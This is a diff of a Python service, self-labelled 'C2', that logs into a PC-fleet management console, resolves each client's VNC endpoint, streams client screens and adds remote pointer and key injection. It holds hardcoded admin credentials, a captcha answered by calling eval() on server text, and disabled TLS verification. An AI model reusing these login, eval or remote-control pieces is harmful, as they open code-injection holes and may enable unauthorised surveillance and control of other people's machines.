@@ -40,15 +40,20 @@ AUTH_TOKEN=open('/root/c2/auth_token.txt').read().strip()
 PSK=open('/root/c2/psk.txt').read().strip()
 HKDF_INFO=b"c2lab-v2|ecdh-session"
 PW="OnPxe"
-SCALE=(int(os.environ.get("C2_ENC_SCALE") or 960), 540)  # 단일 변수 부하 조정 — 해상도 축소(예: C2_ENC_SCALE=480)
+SCALE=(int(os.environ.get("C2_ENC_SCALE") or 1280), 720)  # 인코딩 폭 — 960픽셀은 작은 플레이어에서 식별 곤란(운영 피드백) 1280 기본. 부하되면 C2_ENC_SCALE=960/480 환경변수로 축소 가능 (1920x1080 소스, 15fps)
 SEATS_FILE="/root/c2/seats.json"
 
 FFMPEG = shutil.which("ffmpeg") or "ffmpeg"
-H264_FPS = 15           # 타깃 프레임레이트 — 1 vCPU 대응: 좌석당 인코더 CPU 절감 (24 → 15)
+H264_FPS = int(os.environ.get("C2_H264_FPS") or 12)  # 1 vCPU 실시간성 우선(15→12fps: CPU/pipe 대역폭 20% 절감, 시간축 밀림 방지)
+# 프레임 단위 세그먼트 조각화 — 초저지연 핵심. frag_keyframe은 키프레임(=GOP) 때만 mp4 조각을
+# 내놓아 GOP에 비례하는 배치 지연이 생김(실측: GOP 15 = p50 1.035s). C2_FRAG_MS로 프레임
+# 목표 조각화 간격(ms): 프레임 주기(12fps=83.3ms)보다 작아야 1프레임=1세그먼트 유지.
+C2_FRAG_MS = int(os.environ.get("C2_FRAG_MS") or max(45, int(1000 / max(H264_FPS, 1)) - 15))
 FULL_TIMEOUT = 60.0     # full/본문 수신 타임아웃(초)
 POLL_IDLE = 0.7         # 폴링 모드 증분 요청 무응답 판정(초) — v2 3.0에서 단축
 CONT_TIMEOUT = 2.0      # continuous 모드 서버 푸시 대기(초) — 정적 화면이면 이 간격으로 idle
-PUSHQ_MAX = 24          # 송출 대기 큐 상한(gop=4 → 0.5s/seg 기준 약 24초분, 실제로는 수초 내 소비)
+USE_CONTINUOUS = os.environ.get("C2_RFB_CONTINUOUS", "0") == "1"  # OnPxe VNC 실측상 continuous 미지원(즉시 소켓 종료 + 1.45s 손실) → poll 우선 기본값
+PUSHQ_MAX = 8           # 송출 대기 큐 상한(초과 시 최신 IDR 기준으로 낡은 백로그 플러시 → 지연 누적 차단)
 
 # ---- 정체(wedge) 감지·복구 파라미터 ----
 # 오탐 방지: 정적 화면/네트워크 지연을 정체로 오인하지 않도록 idle 연속 N회 후 능동 프로브로 생존 확인,
@@ -159,17 +164,39 @@ def _mclient_vnc(cfg, timeout=10):
         if result: break
     ws.close(); return result
 
+# ==== [v4.2 input patch] ====
+INPUT_REQ = {}
+INPUT_REQ_LOCK = threading.Lock()
+
+def _rfb_input_enqueue(name, actions):
+    with INPUT_REQ_LOCK:
+        INPUT_REQ.setdefault(name, []).extend(actions)
+# ==== end input patch ====
+
 SEATS = {}; SEATS_LOCK = threading.Lock()
-REFRESH_EVENT = threading.Event()  # 연결 끊김 시에만 재열거 요청
+STATE_LOCK = threading.Lock()       # protects SEAT_META, SEAT_DIRS, SEAT_RESOLVE_FAILS, SEAT_*_FAIL, SEAT_LAST_RESOLVE, SEAT_GHOST_LOGGED (never nested with SEATS_LOCK)
+SEAT_META = {}                      # seat_key -> live winhips row dict
+REFRESH_EVENT = threading.Event()   # wakes resolve_probe_loop on RFB failure / new direct seat
+PROBE_EVENT = REFRESH_EVENT         # alias for clarity
+_TOK_LOCK = threading.Lock()
+_WINHIPS_TOK = None
+_ROSTER_DUMP_LOCK = threading.Lock()
+_LAST_ROSTER_DIGEST = ""
+_LAST_SEATS_DIGEST = ""
+_NOTIFY_LOCK = threading.Lock()
+_NOTIFY_INFLIGHT = False
+_ADMIN_TOKEN = ""
 SEAT_POLL_ONLY = set()             # continuous 미지원으로 확인된 좌석 → 폴링 모드 고정
 SEAT_NO_ZLIB = set()               # ZLIB 디코드 실패 좌석 → Raw만 광고
 SEAT_THREADS = set()                # 실행 중 좌석 스레드 — 중복 스폰 방지 (prune→재입장 레이스 방어)
 SEAT_THREADS_LOCK = threading.Lock()
-MAX_ACTIVE_ENCODERS = 8             # 목록 노드 화면 보장. 1 vCPU라 무제한은 불가, 보는 좌석은 회수 대상에서 제외
+MAX_ACTIVE_ENCODERS = 4             # 1 vCPU 보호 + 2x2 멀티뷰 최대 4대 보장 (8→4로 CPU 포화/50초 TTFF 폭주 차단)
+STREAM_TTL_SEC = 30.0               # 뷰어 keepalive(14s)의 2배 — 이탈 좌석 인코더 잔존 90s→30s 단축
 STT_BY_NAME = {}                    # name -> 좌석 공유 상태(stt) 인덱스 — 인코더 상한 회수용
 STT_BY_NAME_LOCK = threading.Lock()
 _PROCS = set()                      # 살아있는 ffmpeg 자식 — 종료 시 일괄 정리
 _PROCS_LOCK = threading.Lock()
+RFB_FAIL_MIN = 15                   # 연속 연결 실패 이 횟수(초) 넘겨야 목록 fail 마킹 — 일시적 튕김(주소 회전)만으로 좌석이 뷰어 목록에서 숨겨지지 않게 함
 
 def _kill_all_encoders():
     with _PROCS_LOCK:
@@ -203,156 +230,468 @@ def _evict_oldest_encoders(agent_id):
         stt = STT_BY_NAME.get(nm)
         if stt is not None:
             stt.want_stream.clear()
+            stt.feed_wake.set()
+            try: stt.close_rfb()
+            except Exception: pass
             print(f"[{nm}] 인코더 상한({MAX_ACTIVE_ENCODERS}) 초과 — LRU 회수", flush=True)
 
 def _seat_record(name):
-    """좌석 레코드 조회 — PC-001/pc001 혼용 좌석명 호환 (정확 일치 우선, 없으면 정규화 비교)."""
-    rec = SEATS.get(name)
-    if rec is not None:
-        return rec
-    want = _re.sub("[^0-9a-z]", "", (name or "").lower())
-    for k, v in SEATS.items():
-        if _re.sub("[^0-9a-z]", "", k.lower()) == want:
-            return v
-    return None
-SEAT_DIRS = {}   # 좌석 주소 자산 캐시: name -> {"status": "ok"/"fail", "ts": 시각} — ok 상태는 재해석하지 않음(주소 회전 방지)
+    """좌석 레코드 조회 — 정확 일치만 허용 (타매장 동명 좌석 교차 오매칭 방지)."""
+    return SEATS.get(name)
+SEAT_DIRS = {}   # 좌석 주소 자산 캐시: seat_key -> {"status": "ok"/"fail", "ts": 시각}
+SEAT_RESOLVE_FAILS = {}   # seat_key → 주소 해석 연속 실패 횟수
+SEAT_LAST_FAIL = {}       # seat_key → 마지막 해석 실패 시각
+SEAT_LAST_RESOLVE = {}    # seat_key → 해석 성공 시각
+SEAT_FIRST_FAIL = {}      # seat_key → 연속 실패 시작 시각
+SEAT_GHOST_LOGGED = set() # 유령 은닉 1회성 로그 가드
+RESOLVE_FAIL_DROP = 2     # 이 횟수 이상 실패가 PERSIST 경과까지 지속되면 제외
+RESOLVE_FAIL_PERSIST = 45 # 유령 제외 지속 시간(초) — 죽은 좌석을 1분 내 목록에서 제거
+RESOLVE_RETRY_PER_TICK = 8  # 틱당 해석 실패 좌석 재시도 상한
+RESOLVE_CLICK_REVAL = 120   # 클릭 시 이 시간 이상 성공 해석이 오래되었으면 강제 재해석
+RESOLVE_REVAL_SEC = 120     # 좌석 재검증 간격(초)
+RESOLVE_REVAL_BATCH = 24    # 한 프로브 틱의 총 해석 배치 상한
+RESOLVE_PROBE_SEC = 2.5     # resolve 시 종단 TCP 생존 프루브 타임아웃(초) — 0이면 프루브 해제
+SEAT_DIRS_OK_TTL = 300      # 비시청 좌석의 rfb=ok 상태 TTL(초)
 
-def refresh_seats():
-    """winhips C2에서 현재 직결 좌석 주소를 재열거 → SEATS 갱신. 변경 감지 시 로그."""
+def _norm_seat(nm): return _re.sub("[^0-9a-z]", "", (nm or "").lower())
+
+def _has_seat(name):
+    with SEATS_LOCK:
+        return name in SEATS
+
+def _load_admin_token():
+    global _ADMIN_TOKEN
     try:
-        cap = _http_get(CBASE + "/api/captcha")
-        key = cap["data"]["key"]; q = cap["data"]["q"]
-        ans = int(eval(q.split("=")[0].strip()))
-        resp = _http_post(CBASE + "/api/login", {"username":"admin","password":"123123","captchaKey":key,"captchaAns":str(ans)})
-        token = resp.get("data", {}).get("token")
-        if not token: return 0
-        clients = _http_get(CBASE + "/api/clients", token)
-        data = clients.get("data")
-        if isinstance(data, dict):
-            for k in ("data","list","clients","items"):
-                if k in data and isinstance(data[k], list): data = data[k]; break
-        # winhips 로스터 덤프 — 뷰어 장비목록 소스 (/tools 정적 라우트로 서빙)
+        with open("/root/c2/env.systemd", "r", encoding="utf-8", errors="replace") as f:
+            for line in f:
+                s = line.strip()
+                if s.startswith("ADMIN_TOKEN="):
+                    _ADMIN_TOKEN = s.split("=", 1)[1].strip().strip('"').strip("'")
+                    return
+    except Exception:
+        pass
+
+def _notify_c2server_roster():
+    global _NOTIFY_INFLIGHT
+    if not _ADMIN_TOKEN:
+        return
+    with _NOTIFY_LOCK:
+        if _NOTIFY_INFLIGHT:
+            return
+        _NOTIFY_INFLIGHT = True
+    def _post():
+        global _NOTIFY_INFLIGHT
         try:
-            os.makedirs("/root/c2/tools", exist_ok=True)
-            roster = []
-            for c in (data if isinstance(data, list) else []):
-                pc = c.get("pcname") or ""
-                ip = c.get("ip") or ""
-                lan = c.get("lanip") or ""
-                # rfb: SEAT_DIRS에서 좌석별 VNC 연결 실측 상태 (None=미시청/미검증, ok/fail=최근 시도 결과)
-                # 뷰어 목록 필터가 사용 — fail 최근 건만 숨김 (복구 좌석 영구 격리 방지)
-                _sd = SEAT_DIRS.get(pc)
-                roster.append({
-                    "pcname": pc, "ip": ip, "lanip": lan,
-                    "mac": c.get("mac") or "", "state": c.get("state"),
-                    "gamenames": str(c.get("gamenames") or ""), "uptime": c.get("uptime"),
-                    "direct": bool(ip and ip == lan),
-                    "agent_id": ("onpxe-" + pc) if pc else "",
-                    "streamable": bool(ip and ip == lan and pc),
-                    "rfb": ({"status": _sd.get("status"), "ts": _sd.get("ts")} if _sd else None),
-                })
-            tmp = "/root/c2/tools/winhips_clients.json.tmp"
-            with open(tmp, "w", encoding="utf-8") as f:
-                json.dump({"clients": roster, "updated_at": int(time.time())}, f, ensure_ascii=False)
-            os.replace(tmp, "/root/c2/tools/winhips_clients.json")
-        except Exception as e:
-            print(f"[refresh] roster dump ERR {type(e).__name__}: {str(e)[:60]}", flush=True)
-        # 시청 좌석 = winhips 직결 전좌석 (ip==lanip, 게임 종류 무관) — winhips_clients.json의 direct 조건과 동일하게 유지 (목록 동기화 규칙)
-        direct = [c for c in data if c.get("ip") == c.get("lanip") and c.get("pcname")]
-        # 주소 스티키: ok 상태 좌석은 재해석하지 않음 — winhips 터널 회전 폭탄 방지 (실패/신규 좌석만 재해석)
+            ctx = ssl._create_unverified_context()
+            req = urllib.request.Request(
+                "https://127.0.0.1:8443/admin/roster-notify",
+                data=b"{}",
+                method="POST",
+                headers={"X-Auth-Token": _ADMIN_TOKEN, "Content-Type": "application/json"},
+            )
+            with urllib.request.urlopen(req, context=ctx, timeout=2) as _:
+                pass
+        except Exception:
+            pass
+        finally:
+            with _NOTIFY_LOCK:
+                _NOTIFY_INFLIGHT = False
+    threading.Thread(target=_post, daemon=True).start()
+
+def _winhips_login():
+    cap = _http_get(CBASE + "/api/captcha")
+    key = cap["data"]["key"]; q = cap["data"]["q"]
+    ans = int(eval(q.split("=")[0].strip()))
+    resp = _http_post(CBASE + "/api/login", {"username":"admin","password":"123123","captchaKey":key,"captchaAns":str(ans)})
+    return resp.get("data", {}).get("token")
+
+def _winhips_get_token(force=False):
+    global _WINHIPS_TOK
+    with _TOK_LOCK:
+        if _WINHIPS_TOK and not force:
+            return _WINHIPS_TOK
+    tok = _winhips_login()
+    with _TOK_LOCK:
+        _WINHIPS_TOK = tok
+    return tok
+
+def _winhips_fetch_clients():
+    for attempt in range(2):
+        tok = _winhips_get_token(force=(attempt > 0))
+        if not tok:
+            continue
+        try:
+            cl = _http_get(CBASE + "/api/clients", tok)
+            if isinstance(cl, dict) and cl.get("code") in (401, 403):
+                continue
+            data = cl.get("data")
+            if isinstance(data, dict):
+                for k in ("data", "list", "clients", "items"):
+                    if k in data and isinstance(data[k], list):
+                        data = data[k]; break
+            if isinstance(data, list):
+                return data, tok
+        except Exception:
+            if attempt == 0:
+                continue
+            raise
+    return [], None
+
+def _find_row_key(token, seat_key):
+    """winhips /api/clients에서 seat_key의 key 찾기 — SEAT_META 우선, 정확 일치/disambiguated 지원."""
+    with STATE_LOCK:
+        m = SEAT_META.get(seat_key)
+        if m and m.get("key"):
+            return m.get("key")
+    cl = _http_get(CBASE + "/api/clients", token)
+    data = cl.get("data")
+    if isinstance(data, dict):
+        for k in ("data", "list", "clients", "items"):
+            if k in data and isinstance(data[k], list): data = data[k]; break
+    rows = data if isinstance(data, list) else []
+    base_pc = seat_key.split("@", 1)[0]
+    suffix = seat_key.split("@", 1)[1] if "@" in seat_key else ""
+    for c in rows:
+        if c.get("pcname") == base_pc:
+            if not suffix:
+                return c.get("key")
+            ip = str(c.get("ip") or "")
+            if ip.endswith("." + suffix):
+                return c.get("key")
+    return None
+
+def _build_live_meta(raw_rows):
+    """물리 장비(MAC, 없으면 ip+norm_pcname) 기준 dedupe + 동명 타매장 충돌 회피 키 생성."""
+    by_phys = {}
+    for c in raw_rows:
+        pc = (c.get("pcname") or "").strip()
+        ip = (c.get("ip") or "").strip()
+        lan = (c.get("lanip") or "").strip()
+        if not (pc and ip and lan):
+            continue
+        mac = (c.get("mac") or "").strip().lower()
+        phys = ("mac:" + mac) if mac else f"ip:{ip}|{_norm_seat(pc)}"
+        prev = by_phys.get(phys)
+        if prev is None:
+            by_phys[phys] = c
+        else:
+            prev_direct = (prev.get("ip") == prev.get("lanip"))
+            cur_direct = (ip == lan)
+            if cur_direct and not prev_direct:
+                by_phys[phys] = c
+
+    # exact pcname 충돌 검사 — 서로 다른 물리 장비가 같은 pcname 문자열을 쓸 때만 @x.y 접미사 부여
+    counts = {}
+    for c in by_phys.values():
+        pc = (c.get("pcname") or "").strip()
+        counts[pc] = counts.get(pc, 0) + 1
+
+    meta = {}
+    for c in by_phys.values():
+        pc = (c.get("pcname") or "").strip()
+        ip = (c.get("ip") or "").strip()
+        if counts.get(pc, 0) > 1:
+            parts = ip.split(".")
+            tag = ".".join(parts[-2:]) if len(parts) == 4 else ip
+            sk = f"{pc}@{tag}"
+        else:
+            sk = pc
+        meta[sk] = c
+    return meta
+
+def _hot_seat_names(now_ts=None):
+    if now_ts is None:
+        now_ts = time.time()
+    with STT_BY_NAME_LOCK:
+        return {nm for nm, stt in STT_BY_NAME.items()
+                if stt.want_stream.is_set() and now_ts < stt.stream_deadline}
+
+def _resolve_seat(seat_key, keyc, token, hot_names=None):
+    """주소 해석 시도 — resolve_probe_loop와 stream_start 클릭 강제 재해석의 공용 본체."""
+    if hot_names is None:
+        hot_names = set()
+    def _record_fail(msg):
+        now_f = time.time()
+        drop = False
+        with STATE_LOCK:
+            cnt = SEAT_RESOLVE_FAILS.get(seat_key, 0) + 1
+            SEAT_RESOLVE_FAILS[seat_key] = cnt
+            ff = SEAT_FIRST_FAIL.setdefault(seat_key, now_f)
+            SEAT_LAST_FAIL[seat_key] = now_f
+            if cnt >= RESOLVE_FAIL_DROP and (now_f - ff) >= RESOLVE_FAIL_PERSIST and seat_key not in hot_names:
+                drop = True
+                if seat_key not in SEAT_GHOST_LOGGED:
+                    SEAT_GHOST_LOGGED.add(seat_key)
+                    print(f"[resolve] {seat_key} 해석 실패 지속({cnt}회, {now_f-ff:.0f}s) — 즉시 제외", flush=True)
+        if drop:
+            with SEATS_LOCK:
+                SEATS.pop(seat_key, None)
+        print(f"[resolve] {seat_key} {msg} (n={cnt})", flush=True)
+        return False
+
+    try:
+        u = _http_get(CBASE + "/api/remote-url?key=" + urllib.parse.quote(keyc, safe=""), token)
+        cfg = _decode_remote_url(u["data"]["url"])
+        vnc = _mclient_vnc(cfg)
+    except Exception as ext:
+        return _record_fail(f"주소 해석 실패 {type(ext).__name__} {str(ext)[:60]}")
+    la = vnc.get("LanAddr") if isinstance(vnc, dict) else None
+    vp = vnc.get("VncPost") if isinstance(vnc, dict) else None
+    if la is None or not vp:
+        return _record_fail("VNC 종단 미제공")
+    addr = {"host": _socket.inet_ntoa(struct.pack("<I", la)), "port": vp}
+    if RESOLVE_PROBE_SEC > 0:
+        try:
+            _pr = _socket.create_connection((addr["host"], addr["port"]), timeout=RESOLVE_PROBE_SEC)
+            _pr.close()
+        except Exception as pex:
+            return _record_fail(f"종단 미도달 {addr['host']}:{addr['port']} {type(pex).__name__}")
+    now_ok = time.time()
+    with STATE_LOCK:
+        SEAT_RESOLVE_FAILS.pop(seat_key, None)
+        SEAT_FIRST_FAIL.pop(seat_key, None)
+        SEAT_LAST_FAIL.pop(seat_key, None)
+        SEAT_GHOST_LOGGED.discard(seat_key)
+        SEAT_LAST_RESOLVE[seat_key] = now_ok
+        if SEAT_DIRS.get(seat_key, {}).get("status") == "fail":
+            SEAT_DIRS.pop(seat_key, None)
+    with SEATS_LOCK:
+        prev = SEATS.get(seat_key)
+        SEATS[seat_key] = addr
+    if prev != addr:
+        print(f"[resolve] {seat_key} 주소 갱신 {addr['host']}:{addr['port']}", flush=True)
+    return True
+
+def dump_winhips_roster(force_notify=False):
+    """SEAT_META + SEATS + SEAT_DIRS 스냅샷으로 winhips_clients.json 원자적 덤프 + c2server 푸시 알림."""
+    global _LAST_ROSTER_DIGEST, _LAST_SEATS_DIGEST
+    now_d = time.time()
+    with _ROSTER_DUMP_LOCK:
         with SEATS_LOCK:
-            _have = set(SEATS)
-        _need_refresh = [c for c in direct if c.get("pcname") not in _have or SEAT_DIRS.get(c.get("pcname"), {}).get("status") != "ok"]
-        direct = _need_refresh + [c for c in direct if c.get("pcname") in SEATS and SEAT_DIRS.get(c.get("pcname"), {}).get("status") == "ok"]
-        # NOTE: _one 실행은 _need_refresh만 — ok 좌석은 fresh에 이미 SEATS 값을 그대로 쓴다(아래 fresh 초기화 수정 참고).
-        fresh = {}; fresh_lock = threading.Lock()
-        with SEATS_LOCK:
-            for _nm in [c.get("pcname") for c in direct]:
-                if SEAT_DIRS.get(_nm, {}).get("status") == "ok" and _nm in SEATS:
-                    fresh[_nm] = dict(SEATS[_nm])
-        def _one(c):
-            pcname = c.get("pcname"); keyc = c.get("key")
+            seats_snap = dict(SEATS)
+        with STATE_LOCK:
+            meta_snap = dict(SEAT_META)
+            dirs_snap = dict(SEAT_DIRS)
+            blocked = {nm for nm, cnt in SEAT_RESOLVE_FAILS.items()
+                       if cnt >= RESOLVE_FAIL_DROP and now_d - SEAT_FIRST_FAIL.get(nm, now_d) >= RESOLVE_FAIL_PERSIST}
+
+        seats_payload = [{"name": nm, "host": seats_snap[nm]["host"], "port": seats_snap[nm]["port"]}
+                         for nm in sorted(seats_snap)]
+        seats_digest = hashlib.sha1(json.dumps(seats_payload, sort_keys=True).encode()).hexdigest()
+        if seats_digest != _LAST_SEATS_DIGEST:
             try:
-                u = _http_get(CBASE + "/api/remote-url?key=" + urllib.parse.quote(keyc, safe=""), token)
-                cfg = _decode_remote_url(u["data"]["url"])
-                vnc = _mclient_vnc(cfg)
-            except Exception as ext:
-                print(f"[refresh] {pcname} 좌석 주소 해석 실패: {type(ext).__name__} {str(ext)[:60]}", flush=True)
-                return
-            if not vnc:
-                print(f"[refresh] {pcname} VNC 종단 미제공 (주소 해석은 성공)", flush=True)
-                return
-            la = vnc.get("LanAddr"); vp = vnc.get("VncPost")
-            if la is not None and vp:
-                with fresh_lock:
-                    fresh[pcname] = {"host": _socket.inet_ntoa(struct.pack("<I", la)), "port": vp}
-        ths = [threading.Thread(target=_one, args=(c,)) for c in _need_refresh]
-        for t in ths: t.start()
-        for t in ths: t.join()
-        eligible = {c.get("pcname") for c in direct}
+                stmp = SEATS_FILE + ".tmp"
+                with open(stmp, "w", encoding="utf-8") as f:
+                    json.dump(seats_payload, f)
+                os.replace(stmp, SEATS_FILE)
+                _LAST_SEATS_DIGEST = seats_digest
+            except Exception:
+                pass
+
+        roster = []
+        for sk in sorted(meta_snap):
+            if sk in blocked or sk not in seats_snap:
+                continue
+            c = meta_snap[sk]
+            pc = c.get("pcname") or sk
+            ip = c.get("ip") or ""
+            lan = c.get("lanip") or ""
+            _sd = dirs_snap.get(sk)
+            roster.append({
+                "pcname": pc, "seat_key": sk, "ip": ip, "lanip": lan,
+                "mac": c.get("mac") or "", "state": c.get("state"),
+                "gamenames": str(c.get("gamenames") or ""),
+                "gamelist": str(c.get("gamelist") or ""),
+                "uptime": c.get("uptime"),
+                "direct": bool(ip and ip == lan),
+                "agent_id": "onpxe-" + sk,
+                "streamable": bool(ip and ip == lan and pc),
+                "rfb": ({"status": _sd.get("status"), "ts": _sd.get("ts")} if _sd else None),
+            })
+
+        digest = hashlib.sha1(json.dumps(roster, sort_keys=True, ensure_ascii=False).encode()).hexdigest()
+        out_path = "/root/c2/tools/winhips_clients.json"
+        need_write = force_notify or (digest != _LAST_ROSTER_DIGEST) or (not os.path.exists(out_path))
+        if need_write:
+            try:
+                os.makedirs("/root/c2/tools", exist_ok=True)
+                tmp = out_path + ".tmp"
+                with open(tmp, "w", encoding="utf-8") as f:
+                    json.dump({"clients": roster, "updated_at": int(now_d)}, f, ensure_ascii=False)
+                os.replace(tmp, out_path)
+                _LAST_ROSTER_DIGEST = digest
+                _notify_c2server_roster()
+            except Exception as e:
+                print(f"[refresh] roster dump ERR {type(e).__name__}: {str(e)[:60]}", flush=True)
+
+def roster_sync_once():
+    """빠른 목록 동기화(VNC 프로브 없음, ~150ms): 퇴장 좌석 즉시 정리 + 신규 직결 좌석 프로브 기상."""
+    try:
+        raw_rows, _tok = _winhips_fetch_clients()
+        if not raw_rows:
+            return 0
+        live_meta = _build_live_meta(raw_rows)
+        now_s = time.time()
+        hot = _hot_seat_names(now_s)
+
+        with STATE_LOCK:
+            SEAT_META.clear()
+            SEAT_META.update(live_meta)
+            # 퇴장 좌석 상태 정리 (시청 중 좌석 제외)
+            stale_keys = [k for k in set(SEAT_DIRS) | set(SEAT_RESOLVE_FAILS) | set(SEAT_FIRST_FAIL) | set(SEAT_LAST_FAIL) | set(SEAT_LAST_RESOLVE)
+                          if k not in live_meta and k not in hot]
+            for k in stale_keys:
+                SEAT_DIRS.pop(k, None)
+                SEAT_RESOLVE_FAILS.pop(k, None)
+                SEAT_FIRST_FAIL.pop(k, None)
+                SEAT_LAST_FAIL.pop(k, None)
+                SEAT_LAST_RESOLVE.pop(k, None)
+                SEAT_GHOST_LOGGED.discard(k)
+            # 비시청 좌석의 낡은 rfb=ok TTL 만료
+            exp_ok = [k for k, v in SEAT_DIRS.items()
+                      if v.get("status") == "ok" and k not in hot and (now_s - v.get("ts", 0.0)) > SEAT_DIRS_OK_TTL]
+            for k in exp_ok:
+                SEAT_DIRS.pop(k, None)
+
         with SEATS_LOCK:
-            carried = {nm: SEATS[nm] for nm in eligible if nm not in fresh and nm in SEATS}
-            fresh_all = dict(fresh); fresh_all.update(carried)
-            if carried:
-                print(f"[refresh] 해석 실패 보류 좌석 이전값 재사용 {len(carried)}대: {sorted(carried)[:12]}", flush=True)
-            # 시청 중 좌석은 로스터 깜빡임으로 치우지 않음. stream_start 킵얼라이브(deadline)가
-            # 살아있는 동안 이전 VNC 주소를 유지해 rfb 스레드가 "좌석 치워짐"으로 죽지 않게 한다.
-            now = time.time()
-            with STT_BY_NAME_LOCK:
-                hot = {nm for nm, stt in STT_BY_NAME.items()
-                       if stt.want_stream.is_set() and now < stt.stream_deadline}
-            held = {nm: SEATS[nm] for nm in hot if nm not in fresh_all and nm in SEATS}
-            if held:
-                fresh_all.update(held)
-                print(f"[refresh] 시청 중 좌석 유예 유지 {len(held)}대: {sorted(held)[:12]}", flush=True)
-            changed = (set(SEATS) != set(fresh_all)) or any(SEATS.get(n) != fresh_all[n] for n in fresh_all)
-            SEATS.clear(); SEATS.update(fresh_all)
-        # 부팅 캐시만 유지 — 평시 소스는 winhips live 재구성 (seats.json은 스냅샷이 아닌 캐시)
-        try:
-            with open(SEATS_FILE, "w", encoding="utf-8") as f:
-                json.dump([{"name": nm, "host": fresh_all[nm]["host"], "port": fresh_all[nm]["port"]} for nm in sorted(fresh_all)], f)
-        except Exception: pass
-        if changed:
-            print(f"[refresh] 좌석 {len(fresh)}대 주소 갱신 (변경 감지됨)", flush=True)
-        return len(fresh)
+            dropped = [k for k in list(SEATS) if k not in live_meta and k not in hot]
+            for k in dropped:
+                SEATS.pop(k, None)
+            have_seats = set(SEATS)
+
+        if dropped:
+            print(f"[roster] 퇴장 좌석 제거 {len(dropped)}대: {sorted(dropped)[:12]}", flush=True)
+
+        dump_winhips_roster()
+
+        need_probe = any((c.get("ip") and c.get("ip") == c.get("lanip") and sk not in have_seats)
+                         for sk, c in live_meta.items())
+        if need_probe:
+            PROBE_EVENT.set()
+        return len(live_meta)
     except Exception as e:
-        print(f"[refresh] ERR {type(e).__name__}: {str(e)[:70]}", flush=True)
+        print(f"[roster] ERR {type(e).__name__}: {str(e)[:80]}", flush=True)
         return 0
 
-def refresh_loop():
-    refresh_seats()
+def resolve_probe_once():
+    """느린 VNC 주소 해석/생존 프로브 워커 — 목록 동기화와 완전 분리. NAT 좌석은 스킵."""
+    try:
+        tok = _winhips_get_token()
+        if not tok:
+            return 0
+        now_t = time.time()
+        hot = _hot_seat_names(now_t)
+        with SEATS_LOCK:
+            have = set(SEATS)
+        with STATE_LOCK:
+            meta_snap = dict(SEAT_META)
+            dirs_snap = dict(SEAT_DIRS)
+            fails_snap = dict(SEAT_RESOLVE_FAILS)
+            last_fail_snap = dict(SEAT_LAST_FAIL)
+            last_res_snap = dict(SEAT_LAST_RESOLVE)
+
+        # 직결(ip == lanip) 좌석만 프로브 (NAT 좌석 슬롯 낭비 제거)
+        direct = [(sk, c) for sk, c in meta_snap.items()
+                  if c.get("ip") and c.get("ip") == c.get("lanip") and sk not in hot]
+        if not direct:
+            return 0
+
+        failing = sorted([sk for sk, _ in direct if sk in fails_snap],
+                         key=lambda k: last_fail_snap.get(k, 0.0))[:RESOLVE_RETRY_PER_TICK]
+        failing_set = set(failing)
+
+        candidates = []
+        for sk, c in direct:
+            st_status = dirs_snap.get(sk, {}).get("status")
+            stale_res = (now_t - last_res_snap.get(sk, 0.0)) > RESOLVE_REVAL_SEC
+            if sk not in have or st_status == "fail" or sk in failing_set or stale_res:
+                candidates.append((sk, c))
+
+        # 미시도(0) 최우선, 그 다음 오래된 시도 순으로 정렬 후 배치 상한 적용
+        candidates.sort(key=lambda item: max(last_fail_snap.get(item[0], 0.0), last_res_snap.get(item[0], 0.0)))
+        batch = candidates[:RESOLVE_REVAL_BATCH]
+        if not batch:
+            return 0
+
+        ok_cnt = 0
+        ok_lock = threading.Lock()
+        def _one(sk, c):
+            nonlocal ok_cnt
+            keyc = c.get("key")
+            if not keyc:
+                return
+            if sk in _hot_seat_names():
+                return
+            if _resolve_seat(sk, keyc, tok, hot_names=hot):
+                with ok_lock:
+                    ok_cnt += 1
+
+        ths = [threading.Thread(target=_one, args=(sk, c)) for sk, c in batch]
+        for t in ths: t.start()
+        for t in ths: t.join()
+
+        dump_winhips_roster()
+        return ok_cnt
+    except Exception as e:
+        import traceback
+        print(f"[probe] ERR {type(e).__name__}: {str(e)[:70]}", flush=True)
+        print(f"[probe] ERR TB {traceback.format_exc()[-400:]}", flush=True)
+        return 0
+
+def roster_sync_loop():
+    roster_sync_once()
     while True:
-        REFRESH_EVENT.wait(timeout=10)   # 10s: 뷰어 장비목록 준실시간 동기화
-        REFRESH_EVENT.clear()
-        refresh_seats()
+        time.sleep(4)
+        roster_sync_once()
+
+def resolve_probe_loop():
+    resolve_probe_once()
+    while True:
+        PROBE_EVENT.wait(timeout=8)
+        PROBE_EVENT.clear()
+        resolve_probe_once()
 
 # ============================ RFB (robust) ============================
 class RFB:
     """websocket 위 RFB 스트림. read(n)는 정확히 n바이트(타임아웃 시 None).
        wait_update()는 비-FramebufferUpdate 메시지 본문까지 소비해 desync를 방지."""
     def __init__(s, w):
-        s.w = w; s.b = b''; s.W = 0; s.H = 0; s.resized = False
+        s.w = w; s.b = bytearray(); s.pos = 0; s.W = 0; s.H = 0; s.resized = False
         s.z = zlib.decompressobj()   # ZLIB 인코딩 연속 스트림 (spec: rect/업데이트 간 유지)
         s.enc_fail = False           # 인코딩 디코드 실패 → 좌석을 Raw 폴백시키는 플래그
     def _f(s, n, t=30):
         s.w.settimeout(t); e = time.time() + t
-        while len(s.b) < n and time.time() < e:
+        while (len(s.b) - s.pos) < n and time.time() < e:
             try:
                 c = s.w.recv()
                 if c is None or c == b'': break
                 if isinstance(c, str): c = c.encode()
-                s.b += c
+                s.b.extend(c)
             except: break
-        return len(s.b) >= n
+        return (len(s.b) - s.pos) >= n
     def read(s, n, t=30):
         if not s._f(n, t): return None
-        o = s.b[:n]; s.b = s.b[n:]; return o
+        start = s.pos
+        end = start + n
+        o = bytes(s.b[start:end])
+        s.pos = end
+        if s.pos == len(s.b):
+            s.b.clear(); s.pos = 0
+        elif s.pos >= 65536:
+            del s.b[:s.pos]; s.pos = 0
+        return o
     def send(s, d):
         if isinstance(d, str): d = d.encode()
         s.w.send(d, opcode=2)
 
     def _skip(s, n, t=FULL_TIMEOUT):
         return s.read(n, t) is not None
+
+    def send_pointer(s, x, y, mask=0):
+        s.send(struct.pack(">BBHHHBB", 5, mask, 0, x, y, 0, 0))
+
+    def send_key(s, keysym, down):
+        s.send(struct.pack(">BBxxI", 4, 1 if down else 0, keysym))
 
     def request_update(s, W, H, incremental):
         s.send(struct.pack(">BBHHHH", 3, 1 if incremental else 0, 0, 0, W, H))
@@ -410,9 +749,15 @@ class RFB:
         return s.wait_update(fb, W, H, idle_timeout if incremental else FULL_TIMEOUT, body_timeout)
 
